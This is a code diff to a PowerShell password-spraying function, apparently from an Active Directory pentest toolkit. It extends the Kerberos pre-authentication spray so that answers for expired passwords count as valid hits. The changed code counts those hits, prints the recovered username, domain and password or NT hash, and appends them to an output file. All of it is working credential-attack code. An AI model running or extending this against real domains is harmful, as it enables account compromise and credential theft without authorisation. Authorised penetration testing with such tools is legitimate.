@@ -231,6 +231,8 @@ function Invoke-PasswordSpray {
       offering RC4-HMAC only (the RC4 check), with no delay between them
     - A KDC_ERR_ETYPE_NOSUPP answer to an NT hash is confirmed with one more attempt with a
       random hash - one failed logon (4771) per such answer
+    - A KDC_ERR_KEY_EXPIRED answer is a correct secret whose password is expired or must change
+      at next logon; it is reported as valid (no ticket issued) and needs no extra request
 #>
     [CmdletBinding(DefaultParameterSetName='UserList')]
     param(
@@ -282,10 +284,8 @@ function Invoke-PasswordSpray {
 
     begin {
         # 'return' inside begin{} ends the block, not the function - process{} and end{}
-        # still run. Every abort below therefore has to say so, and both later blocks have
-        # to honour it. Without this a refused run still walked into end{}, where
-        # ($endTime - $startTime) failed on a $startTime that was never set, so the caller
-        # got the real error followed by an op_Subtraction one.
+        # still run. Every abort below therefore has to set this flag, and both later blocks
+        # have to honour it; otherwise end{} subtracts from a $startTime that was never set.
         $abortRun = $false
 
         # Validate parameters - exactly one source of secrets. A password and an NT hash are
@@ -340,15 +340,10 @@ function Invoke-PasswordSpray {
 
             Write-Host "[*] Auto mode: Reading domain lockout policy..." -ForegroundColor Cyan
 
-            # Read the lockout policy off the domain object directly.
-            #
-            # NOT through Get-DomainPasswordPolicy: that is a check module. It hands its
-            # policy object to Show-Object and returns nothing to a caller, so what this
-            # code used to read from it was always $null - the threshold fell back to 0,
-            # the badPwdCount protection below never ran once, and the console announced
-            # "No lockout policy configured" for domains that very much had one. It also
-            # rendered a whole report section, fine-grained policy scan included, into the
-            # middle of the spray output.
+            # Read the lockout policy off the domain object directly, NOT through
+            # Get-DomainPasswordPolicy: that is a check module - it hands its policy object to
+            # Show-Object and returns nothing to a caller, so a caller reads back $null (and it
+            # would render a whole report section into the middle of the spray output).
             $lockoutThreshold    = 0
             $lockoutDurationText = 'unknown'
             $lockoutWindowText   = 'unknown'
@@ -690,6 +685,9 @@ function Invoke-PasswordSpray {
         # NT-hash hits the KDC answered with KDC_ERR_ETYPE_NOSUPP and a wrong hash with
         # KDC_ERR_PREAUTH_FAILED: the hash is right, RC4 is refused for the answer - process{}
         $rc4RefusedValidCount = 0
+        # Correct secret for an account whose password is expired or must change at next logon:
+        # KDC_ERR_KEY_EXPIRED, which the KDC returns only after it has validated the pre-auth.
+        $expiredValidCount = 0
         # Accounts done with before the last secret: their secret was found, or the KDC
         # refuses the encryption type for them whatever the key.
         $finishedAccounts = @{}
@@ -801,38 +799,58 @@ function Invoke-PasswordSpray {
                     }
                 }
 
-                if ($result.Success -or $hashValidRC4Refused) {
-                    if ($result.Success) { $successCount++ } else { $rc4RefusedValidCount++ }
+                # KDC_ERR_KEY_EXPIRED (23) is returned only after the KDC has validated the
+                # pre-authentication: it decrypts the PA-ENC-TIMESTAMP with the key derived from
+                # the secret before it checks whether the password is expired or must change. A
+                # wrong secret fails earlier with KDC_ERR_PREAUTH_FAILED (24). So a 23 is a
+                # correct secret whose password cannot be used for a logon yet - no ticket is
+                # issued, and no confirmation attempt is needed. Literal 23, as for 14/24 above.
+                $passwordExpiredValid = ($result.ErrorCode -eq 23)
+
+                if ($result.Success -or $hashValidRC4Refused -or $passwordExpiredValid) {
+                    if ($result.Success) { $successCount++ }
+                    elseif ($passwordExpiredValid) { $expiredValidCount++ }
+                    else { $rc4RefusedValidCount++ }
                     $finishedAccounts[$username] = $true
 
                     $timestamp = Format-adPEASTime (Get-Date)
                     $credInfo = if ($secretKind -eq 'NTHash') {
+                        $ntMethod = if ($passwordExpiredValid) { "Kerberos Pre-Auth (NT-Hash, RC4-HMAC) - hash valid, password expired (change required)" }
+                                    elseif ($hashValidRC4Refused) { "Kerberos Pre-Auth (NT-Hash, RC4-HMAC) - hash valid, KDC refused RC4" }
+                                    else { "Kerberos Pre-Auth (NT-Hash, RC4-HMAC)" }
                         [PSCustomObject]@{
-                            Username   = $cleanUsername
-                            NTHash     = $secret
-                            Domain     = $targetDomain
-                            Timestamp  = $timestamp
-                            Method     = $(if ($hashValidRC4Refused) { "Kerberos Pre-Auth (NT-Hash, RC4-HMAC) - hash valid, KDC refused RC4" } else { "Kerberos Pre-Auth (NT-Hash, RC4-HMAC)" })
-                            RC4Refused = $hashValidRC4Refused
+                            Username        = $cleanUsername
+                            NTHash          = $secret
+                            Domain          = $targetDomain
+                            Timestamp       = $timestamp
+                            Method          = $ntMethod
+                            RC4Refused      = $hashValidRC4Refused
+                            PasswordExpired = $passwordExpiredValid
                         }
                     } else {
+                        $pwMethod = if ($ComputerDefault) { "Kerberos Pre-Auth (computer default password)" } else { "Kerberos Pre-Auth" }
+                        if ($passwordExpiredValid) { $pwMethod += " - password expired (change required)" }
                         [PSCustomObject]@{
-                            Username  = $cleanUsername
-                            Password  = $secret
-                            Domain    = $targetDomain
-                            Timestamp = $timestamp
-                            Method    = $(if ($ComputerDefault) { "Kerberos Pre-Auth (computer default password)" } else { "Kerberos Pre-Auth" })
+                            Username        = $cleanUsername
+                            Password        = $secret
+                            Domain          = $targetDomain
+                            Timestamp       = $timestamp
+                            Method          = $pwMethod
+                            PasswordExpired = $passwordExpiredValid
                         }
                     }
                     $successfulCreds += $credInfo
 
-                    if ($hashValidRC4Refused) {
+                    if ($passwordExpiredValid) {
+                        $expiredWhat = if ($secretKind -eq 'NTHash') { 'HASH' } else { 'PASSWORD' }
+                        Write-Host "[+] VALID $expiredWhat (password expired - change required): ${cleanUsername}@${targetDomain}:${secret}" -ForegroundColor Yellow
+                    } elseif ($hashValidRC4Refused) {
                         Write-Host "[+] VALID HASH (KDC refused RC4): ${cleanUsername}@${targetDomain}:${secret}" -ForegroundColor Yellow
                     } else {
                         Write-Host "[+] SUCCESS: ${cleanUsername}@${targetDomain}:${secret}" -ForegroundColor Green
                     }
 
-                    # Export to file if specified - a valid hash is a valid credential either way
+                    # Export to file if specified - a valid secret is a valid credential either way
                     if ($OutputFile) {
                         "${cleanUsername}:${secret}" | Out-File -FilePath $OutputFile -Append -Encoding ASCII
                     }
@@ -866,7 +884,7 @@ function Invoke-PasswordSpray {
                 }
             }
 
-            if ($StopOnSuccess -and ($successCount + $rc4RefusedValidCount) -gt 0) {
+            if ($StopOnSuccess -and ($successCount + $rc4RefusedValidCount + $expiredValidCount) -gt 0) {
                 break
             }
         }
@@ -890,7 +908,12 @@ function Invoke-PasswordSpray {
             # KDC_ERR_PREAUTH_FAILED. Kept apart because it yielded no Kerberos ticket.
             Write-Host "  Valid hash:        $rc4RefusedValidCount (KDC refused RC4 - no ticket, NTLM may accept it)" -ForegroundColor Yellow
         }
-        Write-Host "  Failed:            $($totalAttempts - $successCount - $rc4RefusedValidCount - $notTestedCount)"
+        if ($expiredValidCount -gt 0) {
+            # A hit the KDC answered with KDC_ERR_KEY_EXPIRED: the secret is right, the password
+            # is expired or must change at next logon. No ticket issued; still a valid credential.
+            Write-Host "  Valid, expired:    $expiredValidCount (secret correct - password change required, no ticket)" -ForegroundColor Yellow
+        }
+        Write-Host "  Failed:            $($totalAttempts - $successCount - $rc4RefusedValidCount - $expiredValidCount - $notTestedCount)"
         if ($notTestedCount -gt 0) {
             $notTestedReason = if ($secretKind -eq 'NTHash') { 'KDC refused RC4, not confirmable' } else { 'KDC refused AES256' }
             $refusedEType = if ($secretKind -eq 'NTHash') { 'RC4' } else { 'AES256' }
@@ -901,7 +924,7 @@ function Invoke-PasswordSpray {
         }
         Write-Host "  Duration:          $([math]::Round($duration, 2)) seconds"
         Write-Host "  Rate:              $([math]::Round($totalAttempts / $duration, 2)) attempts/sec"
-        if ($OutputFile -and ($successCount + $rc4RefusedValidCount) -gt 0) {
+        if ($OutputFile -and ($successCount + $rc4RefusedValidCount + $expiredValidCount) -gt 0) {
             Write-Host "  Output File:       $OutputFile" -ForegroundColor Green
         }
         Write-Host "============================================================" -ForegroundColor Cyan
